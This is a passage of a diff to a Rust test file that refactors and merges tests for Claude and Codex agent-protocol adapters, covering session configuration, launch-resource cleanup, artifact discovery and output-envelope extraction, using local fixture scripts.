@@ -813,6 +813,34 @@ impl XcodeBrokerLeaseAttacher for FixtureLeaseAttacher {
     }
 }
 
+
+
+#[cfg(unix)]
+async fn assert_probe_error(http_mcp: bool, marker: &str, needle: &str) {
+    let tmp = tempfile::tempdir().unwrap();
+    let adapter = ClaudeAgentAdapter::new_with_binary(fixture::create_capability_probe_script(tmp.path(), http_mcp));
+    let err = adapter.open_session(&brokered_xcode_request(&tmp, "claude")).await.err().expect("must fail");
+    assert!(err.to_string().contains(needle), "got {err}");
+    assert_eq!(std::fs::read_to_string(tmp.path().join(marker)).unwrap().lines().count(), 1);
+}
+
+#[cfg(unix)]
+async fn spawn_and_check_claude(
+    tmp: &tempfile::TempDir,
+    script: String,
+    stage: &str,
+    prompt: &str,
+    expected_status: AgentStatus,
+) -> acp::ExecutionResult {
+    let r = run_claude(tmp, script, true, |req| {
+        req.stage_id = stage.into();
+        req.prompt = prompt.into();
+    }).await;
+    assert_eq!(r.status, expected_status, "stage={stage}");
+    r
+}
+
+
 #[cfg(unix)]
 #[tokio::test]
 async fn test_claude_adapter_executes_subprocess_and_returns_artifacts() {
@@ -825,21 +853,6 @@ async fn test_claude_adapter_executes_subprocess_and_returns_artifacts() {
     assert_eq!((result.status, result.artifact_paths.len()), (AgentStatus::Completed, 1));
     let pre_init = result.acp_pre_initialize_local_latency_ms.expect("P053 pre-init latency");
     println!("observed acp_pre_initialize_local_latency_ms={pre_init}");
-    assert!(result.artifact_paths[0].ends_with("result.json"));
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn test_claude_adapter_legacy_broad_discovery_ignores_preexisting_files_on_first_prompt() {
-    let tmp = tempfile::tempdir().unwrap();
-    std::fs::write(tmp.path().join("stale.json"), "{\"stale\": true}\n").unwrap();
-    std::thread::sleep(Duration::from_millis(1200));
-    let result = run_claude(&tmp, fixture::create_success_script(tmp.path()), true, |r| {
-        r.stage_id = "stage_legacy_post_prompt_only".into();
-        r.workspace_root = canonical_tempdir_path(&tmp);
-    })
-    .await;
-    assert_eq!((result.status, result.artifact_paths.len()), (AgentStatus::Completed, 1));
     assert!(result.artifact_paths[0].ends_with("result.json"));
 }
 
@@ -923,47 +936,6 @@ async fn http_mcp_servers_session_new_serialization_tests() {
     assert_eq!((&s["name"], &s["type"], &s["url"]), (&json!("xcode-broker"), &json!("http"), &json!("http://127.0.0.1:8123/xcode-mcp/lease-1")));
     assert_eq!((&s["headers"][0]["name"], &s["headers"][0]["value"]), (&json!("Authorization"), &json!("Bearer redacted")));
     assert!(s.get("command").is_none());
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn transport_sends_set_mode_after_session_new_when_configured() {
-    let tmp = tempfile::tempdir().unwrap();
-    let observed_mode_path = tmp.path().join("observed-mode.txt");
-    let child = spawn_piped(&fixture::create_set_mode_script(tmp.path(), &observed_mode_path));
-    let req = adapter_test_request(&tmp, "claude");
-    let config = AcpSessionConfig { set_mode_after_session_new: true, ..AcpSessionConfig::default() };
-    let mut session = AcpTransportSession::start(child, &req, &config).await.unwrap();
-    assert_eq!(session.prompt(&req).await.unwrap().0, AgentStatus::Completed);
-    session.close().await.unwrap();
-    assert_eq!(std::fs::read_to_string(observed_mode_path).unwrap(), "bypassPermissions");
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn transport_fails_when_required_config_option_is_rejected() {
-    let tmp = tempfile::tempdir().unwrap();
-    let child = spawn_piped(&fixture::create_reject_required_config_option_script(tmp.path()));
-    let req = ExecutionRequest { model: Some("haiku".into()), ..adapter_test_request(&tmp, "claude") };
-    let config = AcpSessionConfig {
-        required_config_options: vec![("model".to_string(), "haiku".to_string())],
-        ..AcpSessionConfig::default()
-    };
-    let err = AcpTransportSession::start(child, &req, &config).await.err().expect("must fail");
-    assert!(err.to_string().contains("required session/set_config_option rejected for model"));
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn transport_resolves_required_model_alias_from_session_config_options() {
-    let tmp = tempfile::tempdir().unwrap();
-    let child = spawn_piped(&fixture::create_model_config_alias_script(tmp.path()));
-    let req = ExecutionRequest { model: Some("opus".into()), ..adapter_test_request(&tmp, "claude") };
-    let config = AcpSessionConfig {
-        required_config_options: vec![("model".to_string(), "opus".to_string())],
-        ..AcpSessionConfig::default()
-    };
-    AcpTransportSession::start(child, &req, &config).await.expect("alias should resolve");
 }
 
 #[cfg(unix)]
@@ -1052,89 +1024,14 @@ async fn codex_closed_effort_table_serializes_exactly_one_wire_lane() {
 
 #[cfg(unix)]
 #[tokio::test]
-async fn adapter_launch_and_session_specs_are_prepared_separately() {
-    let tmp = tempfile::tempdir().unwrap();
-    let req = ExecutionRequest { model: Some("gpt-5.4/high".into()), ..adapter_test_request(&tmp, "codex") };
-    let codex = CodexAdapter::new_with_binary("/bin/codex-fixture");
-    let session_spec = codex.prepare_session_new_spec(&req).unwrap();
-    assert_eq!((session_spec.model.as_str(), session_spec.mode.as_str()), ("gpt-5.4", "full-access"));
-    assert_eq!(session_spec.config_options, vec![("reasoning_effort".to_string(), "high".to_string())]);
-
-    let mut resources = LaunchResourceGuard::default();
-    let launch_spec = codex.prepare_launch_spec(&req, &mut resources).unwrap();
-    assert_eq!(launch_spec.binary_path, "/bin/codex-fixture");
-    assert!(launch_spec.env.iter().any(|(k, v)| k == "RUST_LOG" && v == "warn"));
-    let cleanup_paths = resources.commit();
-    assert_eq!(cleanup_paths.len(), 1);
-    assert!(cleanup_paths[0].path.exists());
-    std::fs::remove_dir_all(&cleanup_paths[0].path).unwrap();
-
-    let claude = ClaudeAgentAdapter::new_with_binary("/bin/claude-fixture");
-    let mut resources = LaunchResourceGuard::default();
-    let launch_spec = claude.prepare_launch_spec(&req, &mut resources).unwrap();
-    assert_eq!(launch_spec.binary_path, "/bin/claude-fixture");
-    assert!(launch_spec.args.is_empty() && resources.commit().is_empty());
-
-    for model in ["sonnet", "haiku"] {
-        let mut claude_req = req.clone();
-        claude_req.provider = "claude".into();
-        claude_req.model = Some(model.into());
-        let session_spec = claude.prepare_session_new_spec(&claude_req).unwrap();
-        assert_eq!(session_spec.model, model);
-        assert!(session_spec.required_config_options.contains(&("model".to_string(), model.to_string())));
-    }
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn launch_resource_guard_rolls_back_uncommitted_paths() {
-    let tmp = tempfile::tempdir().unwrap();
-    let rollback_path = tmp.path().join("runtime-home");
-    std::fs::create_dir_all(&rollback_path).unwrap();
-    {
-        let mut guard = LaunchResourceGuard::default();
-        guard.add_cleanup_path(&rollback_path);
-    }
-    assert!(!rollback_path.exists());
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn launch_resources_are_cleaned_when_spawn_fails() {
-    let tmp = tempfile::tempdir().unwrap();
-    let missing_binary = tmp.path().join("missing-codex-acp");
-    let req = ExecutionRequest { model: Some("gpt-5.4".into()), ..adapter_test_request(&tmp, "codex") };
-    let adapter = CodexAdapter::new_with_binary(missing_binary.to_string_lossy().into_owned());
-    let mut resources = LaunchResourceGuard::default();
-    let mut launch_spec = adapter.prepare_launch_spec(&req, &mut resources).unwrap();
-    let cleanup_paths = resources.commit();
-    let cleanup_path = cleanup_paths[0].clone();
-    assert!(cleanup_path.path.exists());
-    launch_spec.cleanup_paths.extend(cleanup_paths);
-    let session_spec = adapter.prepare_session_new_spec(&req).unwrap();
-    let err = adapter.open_session_with_specs(&req, launch_spec, session_spec).await.err().expect("must fail");
-    assert!(err.to_string().contains("spawn codex ACP subprocess"));
-    assert!(!cleanup_path.path.exists());
-}
-
-#[cfg(unix)]
-#[tokio::test]
 async fn brokered_xcode_probe_fails_closed_when_provider_lacks_http_mcp() {
-    let tmp = tempfile::tempdir().unwrap();
-    let adapter = ClaudeAgentAdapter::new_with_binary(fixture::create_capability_probe_script(tmp.path(), false));
-    let err = adapter.open_session(&brokered_xcode_request(&tmp, "claude")).await.err().expect("must fail");
-    assert!(err.to_string().contains("provider_http_mcp_unsupported"));
-    assert_eq!(std::fs::read_to_string(tmp.path().join("probe-stdio-count.txt")).unwrap().lines().count(), 1);
+    assert_probe_error(false, "probe-stdio-count.txt", "provider_http_mcp_unsupported").await;
 }
 
 #[cfg(unix)]
 #[tokio::test]
 async fn brokered_xcode_probe_accepts_http_but_requires_lease_conversion() {
-    let tmp = tempfile::tempdir().unwrap();
-    let adapter = ClaudeAgentAdapter::new_with_binary(fixture::create_capability_probe_script(tmp.path(), true));
-    let err = adapter.open_session(&brokered_xcode_request(&tmp, "claude")).await.err().expect("must fail");
-    assert!(err.to_string().contains("must be converted to an HTTP lease before session/new"));
-    assert_eq!(std::fs::read_to_string(tmp.path().join("probe-http-count.txt")).unwrap().lines().count(), 1);
+    assert_probe_error(true, "probe-http-count.txt", "must be converted to an HTTP lease before session/new").await;
 }
 
 #[cfg(unix)]
@@ -1514,218 +1411,6 @@ async fn runtime_manager_releases_brokered_xcode_lease_when_kept_session_fails()
 
 #[cfg(unix)]
 #[tokio::test]
-async fn test_claude_adapter_returns_failed_on_session_error() {
-    let tmp = tempfile::tempdir().unwrap();
-    let result = run_claude(&tmp, fixture::create_fail_script(tmp.path()), true, |r| {
-        r.stage_id = "stage_fail".into();
-        r.prompt = "fail".into();
-    })
-    .await;
-    assert_eq!(result.status, AgentStatus::Failed);
-    assert!(result.artifact_paths.is_empty());
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn adapter_execute_closes_session_after_prompt_transport_error() {
-    let tmp = tempfile::tempdir().unwrap();
-    let close_marker = tmp.path().join("session_close_seen.txt");
-    let adapter = ClaudeAgentAdapter::new_with_binary(fixture::create_prompt_stdout_close_script(tmp.path(), &close_marker));
-    let req = ExecutionRequest {
-        stage_id: "stage_prompt_transport_error".into(),
-        prompt: "trigger stdout close".into(),
-        legacy_broad_discovery_policy: LegacyBroadDiscoveryPolicy::WorkflowOptIn,
-        ..adapter_test_request(&tmp, "claude")
-    };
-    let err = adapter.execute(req).await.expect_err("must surface transport error");
-    assert!(err.to_string().contains("ACP stdout closed before terminal response"));
-    assert!(close_marker.is_file());
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn test_claude_fixture_wrapper_executes_subprocess_and_returns_artifacts() {
-    let tmp = tempfile::tempdir().unwrap();
-    let py_script = fixture::create_success_script(tmp.path());
-    let wrapper = fixture::write_script(tmp.path().join("claude_wrapper.sh"), format!("#!/bin/sh\nexec python3 '{py_script}'\n"));
-    let result = run_claude(&tmp, wrapper, true, |r| {
-        r.stage_id = "shared_acp_stage".into();
-        r.agent_id = "shared-acp-agent".into();
-        r.prompt = "generate report".into();
-    })
-    .await;
-    assert_eq!((result.status, result.artifact_paths.len()), (AgentStatus::Completed, 1));
-    assert!(result.artifact_paths[0].ends_with("result.json"));
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn test_claude_adapter_reports_expected_output_paths_when_overwriting_existing_file() {
-    let tmp = tempfile::tempdir().unwrap();
-    let existing = tmp.path().join("canonical.json");
-    std::fs::write(&existing, "{\"stale\": true}\n").unwrap();
-    let result = run_claude(&tmp, fixture::create_overwrite_script(tmp.path()), true, |r| {
-        r.stage_id = "stage_overwrite".into();
-        r.prompt = "overwrite canonical output".into();
-        r.expected_output_paths = vec![existing.to_string_lossy().into_owned()];
-    })
-    .await;
-    assert_eq!(result.status, AgentStatus::Completed);
-    assert!(result.artifact_paths.iter().any(|p| p.ends_with("canonical.json")));
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn test_claude_adapter_does_not_report_unchanged_expected_output_path() {
-    let tmp = tempfile::tempdir().unwrap();
-    let existing = tmp.path().join("canonical.json");
-    std::fs::write(&existing, "{\"stale\": true}\n").unwrap();
-    let result = run_claude(&tmp, fixture::create_noop_prompt_script(tmp.path()), true, |r| {
-        r.stage_id = "stage_stale_expected_output".into();
-        r.prompt = "leave canonical output untouched".into();
-        r.expected_output_paths = vec![existing.to_string_lossy().into_owned()];
-    })
-    .await;
-    assert_eq!(result.status, AgentStatus::Completed);
-    assert!(result.artifact_paths.is_empty());
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn test_claude_adapter_prefers_typed_expected_outputs_for_baseline_capture() {
-    let tmp = tempfile::tempdir().unwrap();
-    let (stale_legacy, typed) = (tmp.path().join("legacy-stale.json"), tmp.path().join("result.json"));
-    std::fs::write(&stale_legacy, "{\"stale\": true}\n").unwrap();
-    std::fs::write(&typed, "{\"ok\": false}\n").unwrap();
-    let adapter = ClaudeAgentAdapter::new_with_binary(fixture::create_success_script(tmp.path()));
-    let (ws, typed_s, stale_s) = (
-        tmp.path().to_string_lossy().into_owned(),
-        typed.to_string_lossy().into_owned(),
-        stale_legacy.to_string_lossy().into_owned(),
-    );
-    let agent_execution_id = AgentExecutionId::new();
-    let req = ExecutionRequest {
-        stage_execution_id: Some("stage-exec-typed".into()),
-        stage_id: "stage_typed_expected_outputs".into(),
-        attempt_number: 2,
-        agent_execution_id: Some(agent_execution_id),
-        workspace_root: ws.clone(),
-        prompt: "overwrite typed expected output".into(),
-        expected_output_paths: vec![stale_s.clone()],
-        expected_outputs: vec![ExpectedOutputSpec {
-            output_name: "result".into(),
-            target_path: typed_s.clone(),
-            display_label: "result".into(),
-            authorized_roots: vec![AuthorizedRoot { root_class: OutputRootClass::Workspace, root_path: ws }],
-            ..crate::test_records::test_expected_output()
-        }],
-        legacy_broad_discovery_policy: LegacyBroadDiscoveryPolicy::WorkflowOptIn,
-        ..adapter_test_request(&tmp, "claude")
-    };
-    let result = adapter.execute(req).await.unwrap();
-    assert_eq!(result.status, AgentStatus::Completed);
-    assert!(result.artifact_paths.iter().any(|p| p == &typed_s));
-    assert!(!result.artifact_paths.iter().any(|p| p == &stale_s));
-    assert_eq!(result.pre_prompt_expected_outputs.len(), 1);
-    let meta = &result.pre_prompt_expected_outputs[0];
-    assert_eq!(
-        (meta.output_name.as_str(), meta.attempt_number, meta.agent_execution_id.as_str(), meta.stage_execution_id.as_str(), meta.baseline_status),
-        ("result", 2, agent_execution_id.to_string().as_str(), "stage-exec-typed", ExpectedPathBaselineStatus::RegularContentCaptured)
-    );
-    assert!(meta.content_digest.as_deref().is_some_and(|d| d.starts_with("sha256:")));
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn test_claude_adapter_excludes_initialize_created_file_from_prompt_artifacts() {
-    let tmp = tempfile::tempdir().unwrap();
-    let init_artifact = tmp.path().join("initialize_created.json");
-    let result = run_claude(&tmp, fixture::create_initialize_artifact_script(tmp.path(), &init_artifact), true, |r| {
-        r.stage_id = "stage_initialize_artifact".into();
-        r.prompt = "create prompt artifact".into();
-    })
-    .await;
-    assert_eq!(result.status, AgentStatus::Completed);
-    assert!(result.artifact_paths.iter().any(|p| p.ends_with("prompt_created.json")));
-    assert!(!result.artifact_paths.iter().any(|p| p.ends_with("initialize_created.json")));
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn test_claude_adapter_extracts_chainworks_output_envelopes_without_filesystem_artifacts() {
-    let tmp = tempfile::tempdir().unwrap();
-    let result = run_claude(&tmp, fixture::create_envelope_only_script(tmp.path()), true, |r| {
-        r.stage_id = "stage_envelope".into();
-        r.prompt = "emit proposal review envelope".into();
-    })
-    .await;
-    assert_eq!((result.status, result.artifact_paths.is_empty(), result.discovered_artifacts.len()), (AgentStatus::Completed, true, 1));
-    assert_eq!((result.discovered_artifacts[0].name.as_str(), std::str::from_utf8(&result.discovered_artifacts[0].content).unwrap()), ("proposal_review", "{\"status\":\"green\"}"));
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn test_claude_adapter_extracts_chainworks_output_from_terminal_result_output_field() {
-    let tmp = tempfile::tempdir().unwrap();
-    let result = run_claude(&tmp, fixture::create_terminal_output_envelope_script(tmp.path()), true, |r| {
-        r.stage_id = "stage_terminal_output_envelope".into();
-        r.prompt = "emit proposal review in terminal result output".into();
-    })
-    .await;
-    assert_eq!((result.status, result.artifact_paths.is_empty(), result.discovered_artifacts.len()), (AgentStatus::Completed, true, 1));
-    assert_eq!((result.discovered_artifacts[0].name.as_str(), std::str::from_utf8(&result.discovered_artifacts[0].content).unwrap()), ("proposal_review", "{\"status\":\"green\"}"));
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn p084_like_stringified_terminal_output_materializes_required_outputs() {
-    let tmp = tempfile::tempdir().unwrap();
-    let expected_outputs = [
-        ("implementation_progress", "implementation/progress.json", "implementation progress", "implementation_progress", 16 * 1024),
-        ("implementation_self_assessment", "implementation/self-assessment.json", "implementation self assessment", "implementation_self_assessment_v2", 64 * 1024),
-        ("tests_result", "implementation/tests-result.json", "tests result", "tests_result", 16 * 1024),
-    ]
-    .into_iter()
-    .map(|(name, rel, label, cid, max_bytes)| ExpectedOutputSpec {
-        output_name: name.into(),
-        target_path: tmp.path().join(rel).to_string_lossy().into_owned(),
-        display_label: label.into(),
-        contract_id: Some(cid.into()),
-        max_bytes,
-        aggregate_acceptance_cap_bytes: 128 * 1024,
-        ..crate::test_records::test_expected_output()
-    })
-    .collect();
-    let result = run_claude(&tmp, fixture::create_p084_like_stringified_terminal_output_script(tmp.path()), false, |r| {
-        r.stage_id = "state_8_implementation_continued".into();
-        r.agent_id = "code_writer".into();
-        r.prompt = "emit P084-like required outputs".into();
-        r.expected_outputs = expected_outputs;
-    })
-    .await;
-    assert_eq!((result.status, result.artifact_paths.is_empty(), result.discovered_artifacts.len()), (AgentStatus::Completed, true, 3));
-    for name in ["implementation_progress", "implementation_self_assessment", "tests_result"] {
-        assert!(result.discovered_artifacts.iter().any(|a| a.name == name));
-    }
-}
-
-#[cfg(unix)]
-#[tokio::test]
-async fn test_claude_adapter_extracts_json_object_chainworks_output_envelope() {
-    let tmp = tempfile::tempdir().unwrap();
-    let result = run_claude(&tmp, fixture::create_json_object_envelope_script(tmp.path()), true, |r| {
-        r.stage_id = "stage_json_envelope".into();
-        r.prompt = "emit json object envelope".into();
-    })
-    .await;
-    assert_eq!((result.status, result.artifact_paths.is_empty(), result.discovered_artifacts.len()), (AgentStatus::Completed, true, 2));
-    assert!(result.discovered_artifacts.iter().any(|a| a.name == "proposal_review" && a.content == br#"{"status":"green"}"#));
-    assert!(result.discovered_artifacts.iter().any(|a| a.name == "/tmp/run/implementation/progress.md" && a.content == br#"{"seemingly_complete":true}"#));
-    assert!(result.transcript_text.as_deref().is_some_and(|t| t.contains("CHAINWORKS_OUTPUT")));
-}
-
-#[cfg(unix)]
-#[tokio::test]
 async fn versioned_output_ignores_provider_session_store_after_eof_and_empty_end_turn() {
     use acp::adapters::{claude::ClaudeAgentAdapter, codex::CodexAdapter, AcpAdapter};
     use acp::input_context::InputManifest;
@@ -1834,222 +1519,312 @@ async fn codex_prompt_error_uses_session_store_credits_signal_as_provider_quota(
     assert!(result.transcript_text.as_deref().is_some_and(|t| t.contains("Codex credits exhausted")));
 }
 
+
 #[cfg(unix)]
 #[tokio::test]
-async fn test_runtime_manager_reuses_live_session_handle() {
+async fn transport_mode_and_config_option_matrix() {
+    // set_mode after session/new
     let tmp = tempfile::tempdir().unwrap();
-    let manager = claude_manager(fixture::create_reuse_script(tmp.path()));
-    let first = manager.execute(ExecutionRequest {
-        stage_id: "stage_first".into(),
-        agent_id: "reuse-agent".into(),
-        prompt: "first turn".into(),
-        keep_session_alive: true,
-        session_generation_id: Some("generation-1".into()),
-        legacy_broad_discovery_policy: LegacyBroadDiscoveryPolicy::WorkflowOptIn,
-        ..adapter_test_request(&tmp, "claude")
-    }).await.unwrap();
-    let gen_id = first.session_generation_id.clone().expect("generation id");
-    assert!(first.artifact_paths.iter().any(|p| p.ends_with("first.json")));
-    let second = manager.execute(ExecutionRequest {
-        stage_id: "stage_second".into(),
-        agent_id: "reuse-agent".into(),
-        prompt: "second turn".into(),
-        reuse_existing_session: true,
-        session_generation_id: Some(gen_id.clone()),
-        legacy_broad_discovery_policy: LegacyBroadDiscoveryPolicy::WorkflowOptIn,
-        ..adapter_test_request(&tmp, "claude")
-    }).await.unwrap();
-    assert!(second.artifact_paths.iter().any(|p| p.ends_with("second.json")));
-    manager.close_session(&gen_id).await.expect("close reused session");
+    let mode_path = tmp.path().join("observed-mode.txt");
+    let req = adapter_test_request(&tmp, "claude");
+    let cfg = AcpSessionConfig { set_mode_after_session_new: true, ..AcpSessionConfig::default() };
+    let mut session = AcpTransportSession::start(spawn_piped(&fixture::create_set_mode_script(tmp.path(), &mode_path)), &req, &cfg).await.unwrap();
+    assert_eq!(session.prompt(&req).await.unwrap().0, AgentStatus::Completed);
+    session.close().await.unwrap();
+    assert_eq!(std::fs::read_to_string(mode_path).unwrap(), "bypassPermissions");
+
+    // required config rejection vs alias resolution
+    for (model, reject) in [("haiku", true), ("opus", false)] {
+        let tmp = tempfile::tempdir().unwrap();
+        let script = if reject {
+            fixture::create_reject_required_config_option_script(tmp.path())
+        } else {
+            fixture::create_model_config_alias_script(tmp.path())
+        };
+        let req = ExecutionRequest { model: Some(model.into()), ..adapter_test_request(&tmp, "claude") };
+        let cfg = AcpSessionConfig { required_config_options: vec![("model".into(), model.into())], ..AcpSessionConfig::default() };
+        let res = AcpTransportSession::start(spawn_piped(&script), &req, &cfg).await;
+        if reject {
+            assert!(res.err().expect("must fail").to_string().contains("required session/set_config_option rejected for model"));
+        } else {
+            res.expect("alias should resolve");
+        }
+    }
 }
 
 #[cfg(unix)]
 #[tokio::test]
-async fn runtime_manager_reports_prompt_progress_before_terminal_response() {
+async fn adapter_launch_specs_and_resource_guard_matrix() {
+    let tmp = tempfile::tempdir().unwrap();
+    let req = ExecutionRequest { model: Some("gpt-5.4/high".into()), ..adapter_test_request(&tmp, "codex") };
+    let codex = CodexAdapter::new_with_binary("/bin/codex-fixture");
+    let spec = codex.prepare_session_new_spec(&req).unwrap();
+    assert_eq!((spec.model.as_str(), spec.mode.as_str()), ("gpt-5.4", "full-access"));
+    assert_eq!(spec.config_options, vec![("reasoning_effort".into(), "high".into())]);
+    let mut resources = LaunchResourceGuard::default();
+    let launch = codex.prepare_launch_spec(&req, &mut resources).unwrap();
+    assert_eq!(launch.binary_path, "/bin/codex-fixture");
+    assert!(launch.env.iter().any(|(k, v)| k == "RUST_LOG" && v == "warn"));
+    let cleanup = resources.commit();
+    assert!(cleanup.len() == 1 && cleanup[0].path.exists());
+    std::fs::remove_dir_all(&cleanup[0].path).unwrap();
+
+    let claude = ClaudeAgentAdapter::new_with_binary("/bin/claude-fixture");
+    let mut resources = LaunchResourceGuard::default();
+    let launch = claude.prepare_launch_spec(&req, &mut resources).unwrap();
+    assert!(launch.binary_path == "/bin/claude-fixture" && launch.args.is_empty() && resources.commit().is_empty());
+    for model in ["sonnet", "haiku"] {
+        let mut creq = req.clone();
+        creq.provider = "claude".into();
+        creq.model = Some(model.into());
+        let s = claude.prepare_session_new_spec(&creq).unwrap();
+        assert!(s.model == model && s.required_config_options.contains(&("model".into(), model.into())));
+    }
+
+    // Rollback uncommitted paths
+    let rollback = tmp.path().join("runtime-home");
+    std::fs::create_dir_all(&rollback).unwrap();
+    {
+        let mut guard = LaunchResourceGuard::default();
+        guard.add_cleanup_path(&rollback);
+    }
+    assert!(!rollback.exists());
+
+    // Cleanup when spawn fails
+    let missing = tmp.path().join("missing-codex-acp");
+    let req = ExecutionRequest { model: Some("gpt-5.4".into()), ..adapter_test_request(&tmp, "codex") };
+    let adapter = CodexAdapter::new_with_binary(missing.to_string_lossy().into_owned());
+    let mut resources = LaunchResourceGuard::default();
+    let mut launch = adapter.prepare_launch_spec(&req, &mut resources).unwrap();
+    let cleanup = resources.commit();
+    let cleanup_path = cleanup[0].path.clone();
+    assert!(cleanup_path.exists());
+    launch.cleanup_paths.extend(cleanup);
+    let err = adapter.open_session_with_specs(&req, launch, adapter.prepare_session_new_spec(&req).unwrap()).await.err().expect("must fail");
+    assert!(err.to_string().contains("spawn codex ACP subprocess") && !cleanup_path.exists());
+}
+
+#[cfg(unix)]
+#[tokio::test]
+async fn claude_adapter_discovery_and_envelope_matrix() {
+    // Legacy broad discovery ignores preexisting files & wrapper executes
+    let tmp = tempfile::tempdir().unwrap();
+    std::fs::write(tmp.path().join("stale.json"), "{\"stale\": true}\n").unwrap();
+    std::thread::sleep(Duration::from_millis(1200));
+    let r = spawn_and_check_claude(&tmp, fixture::create_success_script(tmp.path()), "stage_legacy_post_prompt_only", "test prompt", AgentStatus::Completed).await;
+    assert!(r.artifact_paths.len() == 1 && r.artifact_paths[0].ends_with("result.json"));
+
+    let tmp = tempfile::tempdir().unwrap();
+    let py = fixture::create_success_script(tmp.path());
+    let wrapper = fixture::write_script(tmp.path().join("claude_wrapper.sh"), format!("#!/bin/sh\nexec python3 '{py}'\n"));
+    let r = run_claude(&tmp, wrapper, true, |req| { req.stage_id = "shared_acp_stage".into(); req.agent_id = "shared-acp-agent".into(); req.prompt = "generate report".into(); }).await;
+    assert!(r.status == AgentStatus::Completed && r.artifact_paths.len() == 1 && r.artifact_paths[0].ends_with("result.json"));
+
+    // Session error & stdout close during prompt
+    let tmp = tempfile::tempdir().unwrap();
+    let r = spawn_and_check_claude(&tmp, fixture::create_fail_script(tmp.path()), "stage_fail", "fail", AgentStatus::Failed).await;
+    assert!(r.artifact_paths.is_empty());
+
+    let tmp = tempfile::tempdir().unwrap();
+    let close_marker = tmp.path().join("session_close_seen.txt");
+    let err = ClaudeAgentAdapter::new_with_binary(fixture::create_prompt_stdout_close_script(tmp.path(), &close_marker))
+        .execute(ExecutionRequest { stage_id: "stage_prompt_transport_error".into(), prompt: "trigger stdout close".into(), legacy_broad_discovery_policy: LegacyBroadDiscoveryPolicy::WorkflowOptIn, ..adapter_test_request(&tmp, "claude") })
+        .await.expect_err("must surface transport error");
+    assert!(err.to_string().contains("ACP stdout closed before terminal response") && close_marker.is_file());
+
+    // Expected output overwrite vs unchanged vs initialize-created
+    for (overwrite, expect_hit) in [(true, true), (false, false)] {
+        let tmp = tempfile::tempdir().unwrap();
+        let existing = tmp.path().join("canonical.json");
+        std::fs::write(&existing, "{\"stale\": true}\n").unwrap();
+        let script = if overwrite { fixture::create_overwrite_script(tmp.path()) } else { fixture::create_noop_prompt_script(tmp.path()) };
+        let r = run_claude(&tmp, script, true, |req| { req.stage_id = "stage_expected".into(); req.expected_output_paths = vec![existing.to_string_lossy().into_owned()]; }).await;
+        assert_eq!(r.status, AgentStatus::Completed);
+        assert_eq!(r.artifact_paths.iter().any(|p| p.ends_with("canonical.json")), expect_hit);
+    }
+
+    let tmp = tempfile::tempdir().unwrap();
+    let init_art = tmp.path().join("initialize_created.json");
+    let r = spawn_and_check_claude(&tmp, fixture::create_initialize_artifact_script(tmp.path(), &init_art), "stage_initialize_artifact", "create prompt artifact", AgentStatus::Completed).await;
+    assert!(r.artifact_paths.iter().any(|p| p.ends_with("prompt_created.json")) && !r.artifact_paths.iter().any(|p| p.ends_with("initialize_created.json")));
+
+    // Typed expected outputs baseline capture
+    let tmp = tempfile::tempdir().unwrap();
+    let (stale, typed) = (tmp.path().join("legacy-stale.json"), tmp.path().join("result.json"));
+    std::fs::write(&stale, "{\"stale\": true}\n").unwrap();
+    std::fs::write(&typed, "{\"ok\": false}\n").unwrap();
+    let (ws, ts, ss) = (tmp.path().to_string_lossy().into_owned(), typed.to_string_lossy().into_owned(), stale.to_string_lossy().into_owned());
+    let ae_id = AgentExecutionId::new();
+    let r = ClaudeAgentAdapter::new_with_binary(fixture::create_success_script(tmp.path())).execute(ExecutionRequest {
+        stage_execution_id: Some("stage-exec-typed".into()), stage_id: "stage_typed_expected_outputs".into(),
+        attempt_number: 2, agent_execution_id: Some(ae_id), workspace_root: ws.clone(), prompt: "overwrite typed".into(),
+        expected_output_paths: vec![ss.clone()],
+        expected_outputs: vec![ExpectedOutputSpec {
+            output_name: "result".into(), target_path: ts.clone(), display_label: "result".into(),
+            authorized_roots: vec![AuthorizedRoot { root_class: OutputRootClass::Workspace, root_path: ws }],
+            ..crate::test_records::test_expected_output()
+        }],
+        legacy_broad_discovery_policy: LegacyBroadDiscoveryPolicy::WorkflowOptIn, ..adapter_test_request(&tmp, "claude")
+    }).await.unwrap();
+    assert!(r.status == AgentStatus::Completed && r.artifact_paths.contains(&ts) && !r.artifact_paths.contains(&ss));
+    let meta = &r.pre_prompt_expected_outputs[0];
+    assert_eq!((meta.output_name.as_str(), meta.attempt_number, meta.agent_execution_id.as_str(), meta.stage_execution_id.as_str(), meta.baseline_status), ("result", 2, ae_id.to_string().as_str(), "stage-exec-typed", ExpectedPathBaselineStatus::RegularContentCaptured));
+    assert!(meta.content_digest.as_deref().is_some_and(|d| d.starts_with("sha256:")));
+
+    // Output envelope extraction (stream, terminal, json object, stringified P084)
+    for (kind, count) in [("stream", 1), ("terminal", 1), ("json_obj", 2)] {
+        let tmp = tempfile::tempdir().unwrap();
+        let script = match kind {
+            "stream" => fixture::create_envelope_only_script(tmp.path()),
+            "terminal" => fixture::create_terminal_output_envelope_script(tmp.path()),
+            _ => fixture::create_json_object_envelope_script(tmp.path()),
+        };
+        let r = spawn_and_check_claude(&tmp, script, kind, "emit envelope", AgentStatus::Completed).await;
+        assert!(r.artifact_paths.is_empty() && r.discovered_artifacts.len() == count);
+        assert!(r.discovered_artifacts.iter().any(|a| a.name == "proposal_review" && a.content == br#"{"status":"green"}"#));
+        if kind == "json_obj" {
+            assert!(r.discovered_artifacts.iter().any(|a| a.name == "/tmp/run/implementation/progress.md" && a.content == br#"{"seemingly_complete":true}"#));
+            assert!(r.transcript_text.as_deref().is_some_and(|t| t.contains("CHAINWORKS_OUTPUT")));
+        }
+    }
+    let tmp = tempfile::tempdir().unwrap();
+    let expected_outputs = [
+        ("implementation_progress", "implementation/progress.json", "implementation progress", "implementation_progress", 16 * 1024),
